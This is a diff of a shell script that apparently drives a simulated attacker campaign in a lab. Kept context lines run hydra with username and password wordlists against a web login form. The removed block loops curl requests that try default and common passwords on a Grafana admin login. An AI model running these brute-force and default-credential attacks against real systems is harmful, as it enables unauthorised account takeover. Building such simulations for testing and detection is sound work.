@@ -22,22 +22,3 @@ hydra -L /scripts/wordlists/users.txt -P /scripts/wordlists/passwords.txt \
   "$TARGET_HOST" http-post-form "/login:username=^USER^&password=^PASS^:F=404" \
   2>&1 | tee -a "$LOG_DIR/attacker-campaign.log"
 log "CREDSTUFF" "supply-chain credential stuffing complete"
-
-if have_pivot; then
-  log "CREDSTUFF" "Trying default admin/admin against mgmt-tier Grafana (${GRAFANA_IP})"
-  code=$(curl -s -o /dev/null -w '%{http_code}' --max-time 5 \
-    -X POST "http://${GRAFANA_IP}:3000/login" \
-    -H 'Content-Type: application/json' \
-    -d '{"user":"admin","password":"admin"}')
-  log "CREDSTUFF" "Grafana login admin/admin -> ${code}"
-  for pass in password admin123 summer2024 123456; do
-    code=$(curl -s -o /dev/null -w '%{http_code}' --max-time 5 \
-      -X POST "http://${GRAFANA_IP}:3000/login" \
-      -H 'Content-Type: application/json' \
-      -d "{\"user\":\"admin\",\"password\":\"${pass}\"}")
-    log "CREDSTUFF" "Grafana login admin/${pass} -> ${code}"
-    sleep 1
-  done
-else
-  log "CREDSTUFF" "No mgmt-tier route yet -- skipping Grafana"
-fi
